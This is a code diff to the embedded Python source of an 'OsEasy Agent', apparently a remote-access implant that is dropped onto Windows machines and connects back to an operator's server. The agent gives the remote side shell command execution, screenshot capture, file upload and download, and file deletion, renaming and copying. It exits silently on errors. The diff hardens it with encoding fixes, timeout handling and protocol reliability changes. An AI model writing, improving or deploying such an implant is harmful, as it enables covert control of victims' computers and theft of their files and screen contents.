@@ -18,7 +18,9 @@ PY_INTERPS = ("auto", "python", "py -3", "python3")
 AGENT_PY = r'''# -*- coding: utf-8 -*-
 # OsEasy Agent (Python) - 反向会话，仅标准库
 import base64
+import locale
 import os
+import shutil
 import socket
 import subprocess
 import sys
@@ -26,12 +28,12 @@ import time
 
 SRV = __OE_SRV__
 PORT = __OE_PORT__
-BUF = 49152
-UP = 3072
 
 
 def _send(sock, line):
-    sock.sendall((line + "\n").encode("ascii"))
+    # 行内容本身都是 ASCII 安全（二进制一律 base64），用 utf-8 只是避免
+    # 非 ASCII 字符在这里抛 UnicodeEncodeError 把整条会话打断
+    sock.sendall((line + "\n").encode("utf-8"))
 
 
 def _b64(text):
@@ -114,6 +116,7 @@ def _shot_png():
 
     raw = bytearray(buf.raw[:w * h * 4])
     raw[0::4], raw[2::4] = raw[2::4], raw[0::4]      # BGRA -> RGBA
+    raw[3::4] = b"\xff" * (w * h)                   # GDI 的 alpha 恒 0，补成不透明
     rows = []
     stride = w * 4
     for y in range(h):
@@ -130,6 +133,13 @@ def _shot_png():
 
 
 def _exec(cmd):
+    """执行命令并把输出统一成 UTF-8。
+
+    中文 Windows 上 cmd.exe 的输出是 GBK，客户端按 UTF-8 解会乱码，所以先用
+    系统首选编码解、再按 UTF-8 编回去。超时兜底：proc.kill() 之后子进程的孙子
+    可能仍持有管道，communicate() 不带超时会永久阻塞，因此必须带超时；
+    第二次超时就关掉读端，返回已能拿到的部分。
+    """
     try:
         proc = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE,
                                 stderr=subprocess.STDOUT)
@@ -137,14 +147,23 @@ def _exec(cmd):
             out = proc.communicate(timeout=120)[0]
         except subprocess.TimeoutExpired:
             proc.kill()
-            out = proc.communicate()[0] + b"\r\n[timeout]"
+            try:
+                out = proc.communicate(timeout=5)[0] + b"\r\n[timeout]"
+            except subprocess.TimeoutExpired:
+                # 孙子进程还握着管道，communicate 不会再返回：关掉读端
+                try:
+                    if proc.stdout is not None:
+                        proc.stdout.close()
+                except Exception:
+                    pass
+                out = b"[timeout] (output not captured)"
     except Exception as exc:
         out = ("exec failed: " + str(exc)).encode("utf-8", "replace")
-    return out or b""
-
-
-def _remote(path):
-    return path
+    try:
+        text = (out or b"").decode(locale.getpreferredencoding(False), "replace")
+    except Exception:
+        text = (out or b"").decode("utf-8", "replace")
+    return text.encode("utf-8", "replace")
 
 
 def main():
@@ -163,7 +182,9 @@ def main():
             sid = str(pid.value)
         except Exception:
             pass
-    _send(sock, "HELLO " + "%s|%s|%s" % (user, sid, host))
+    # HELLO 必须走 base64：中文用户名/机器名用 ASCII 编码会抛
+    # UnicodeEncodeError，被末尾兜底吞掉后表现为“投放成功但等不到反连”
+    _send(sock, "HELLO64 " + _b64("%s|%s|%s" % (user, sid, host)))
 
     while True:
         raw = reader.readline()
@@ -183,7 +204,7 @@ def main():
             elif cmd == "PWD":
                 _send(sock, "PWD " + _b64(os.getcwd()))
             elif cmd == "STAT":
-                path = _remote(_unb64(parts[1]))
+                path = _unb64(parts[1])
                 if not os.path.exists(path):
                     _err(sock, "not found: " + path)
                 else:
@@ -192,34 +213,48 @@ def main():
                     _send(sock, "STAT %s|%d|%d|%s"
                           % (_b64(os.path.abspath(path)), size, _ticks(path), typ))
             elif cmd == "LS":
-                path = _remote(_unb64(parts[1]))
+                # 先收集全部行、最后一次性发 LSB/E.../LSE：边做边发的话，
+                # 中途失败插进来的 ERR 会让客户端按 count 读取时永久错位
+                path = _unb64(parts[1])
                 if not _isdir(path):
                     _err(sock, "not a directory: " + path)
                 else:
-                    names = os.listdir(path)
-                    _send(sock, "LSB %d" % len(names))
-                    for name in names:
+                    rows = []
+                    for name in os.listdir(path):
                         full = os.path.join(path, name)
                         typ = "D" if _isdir(full) else "F"
-                        size = 0 if typ == "D" else os.path.getsize(full)
-                        _send(sock, "E %s|%d|%d|%s"
-                              % (_b64(name), size, _ticks(full), typ))
+                        try:
+                            size = 0 if typ == "D" else os.path.getsize(full)
+                        except OSError:
+                            continue      # 单条取大小失败就跳过，count 相应减少
+                        rows.append("E %s|%d|%d|%s"
+                                    % (_b64(name), size, _ticks(full), typ))
+                    _send(sock, "LSB %d" % len(rows))
+                    for row in rows:
+                        _send(sock, row)
                     _send(sock, "LSE")
             elif cmd == "GETB":
-                path = _remote(_unb64(parts[1]))
+                path = _unb64(parts[1])
                 off = int(parts[2])
                 length = int(parts[3])
                 with open(path, "rb") as fh:
                     fh.seek(off)
                     _blob(sock, "DB", fh.read(length))
             elif cmd == "PUTB":
-                path = _remote(_unb64(parts[1]))
+                # 建目录/开文件必须在 READY 之前：失败时客户端还没开始发分片，
+                # 这时回 ERR 不会插进分片流中间（PS 版也是这个顺序）
+                path = _unb64(parts[1])
+                try:
+                    parent = os.path.dirname(path)
+                    if parent and not os.path.isdir(parent):
+                        os.makedirs(parent, exist_ok=True)
+                    fh = open(path, "wb")
+                except Exception as exc:
+                    _err(sock, "%s: %s" % (type(exc).__name__, exc))
+                    continue
                 _send(sock, "READY")
                 got = 0
-                parent = os.path.dirname(path)
-                if parent and not os.path.isdir(parent):
-                    os.makedirs(parent, exist_ok=True)
-                with open(path, "wb") as fh:
+                try:
                     while True:
                         raw2 = reader.readline()
                         if not raw2:
@@ -227,9 +262,17 @@ def main():
                         body = raw2.decode("ascii", "replace").rstrip("\r\n")
                         if body == "DONE":
                             break
-                        data = base64.b64decode(body)
+                        try:
+                            data = base64.b64decode(body)
+                        except Exception:
+                            # 分片坏了，行流已无法继续对齐：直接断开退出，
+                            # 不能再往流里插 ERR
+                            sock.close()
+                            return
                         fh.write(data)
                         got += len(data)
+                finally:
+                    fh.close()
                 _send(sock, "PUTOK %d" % got)
             elif cmd == "SHOT":
                 try:
@@ -239,27 +282,27 @@ def main():
             elif cmd == "EXEC":
                 _blob(sock, "XB", _exec(_unb64(parts[1])))
             elif cmd == "MKDIR":
-                os.makedirs(_remote(_unb64(parts[1])), exist_ok=True)
+                os.makedirs(_unb64(parts[1]), exist_ok=True)
                 _send(sock, "OK")
             elif cmd == "RM":
-                path = _remote(_unb64(parts[1]))
+                path = _unb64(parts[1])
                 if _isdir(path):
-                    import shutil
-                    shutil.rmtree(path, ignore_errors=True)
+                    # 不要 ignore_errors：删除失败必须回 ERR（PS 版同样回 ERR）
+                    shutil.rmtree(path)
                 elif os.path.exists(path):
                     os.remove(path)
                 _send(sock, "OK")
             elif cmd == "REN":
-                os.replace(_remote(_unb64(parts[1])), _remote(_unb64(parts[2])))
+                # shutil.move 可跨卷（os.replace 跨盘会直接失败）
+                shutil.move(_unb64(parts[1]), _unb64(parts[2]))
                 _send(sock, "OK")
             elif cmd == "CP":
-                src = _remote(_unb64(parts[1]))
-                dst = _remote(_unb64(parts[2]))
-                import shutil
+                src = _unb64(parts[1])
+                dst = _unb64(parts[2])
                 if _isdir(src):
-                    shutil.copytree(src, dst)
+                    shutil.copytree(src, dst, dirs_exist_ok=True)
                 else:
-                    shutil.copyfile(src, dst)
+                    shutil.copy2(src, dst)
                 _send(sock, "OK")
             elif cmd == "BYE":
                 break
@@ -270,16 +313,17 @@ def main():
                 _err(sock, "%s: %s" % (type(exc).__name__, exc))
             except Exception:
                 break
-    try:
-        sock.close()
-    except Exception:
-        pass
+    sock.close()
 
 
 try:
     main()
 except Exception:
-    pass
+    # 静默退出是历史行为（HELLO 的中文用户名曾在这里被整段吞掉，表现为
+    # “投放成功但永远等不到反连”）；排查时设环境变量 OE_DEBUG=1 打印栈
+    if os.environ.get("OE_DEBUG"):
+        import traceback
+        traceback.print_exc()
 '''
 
 
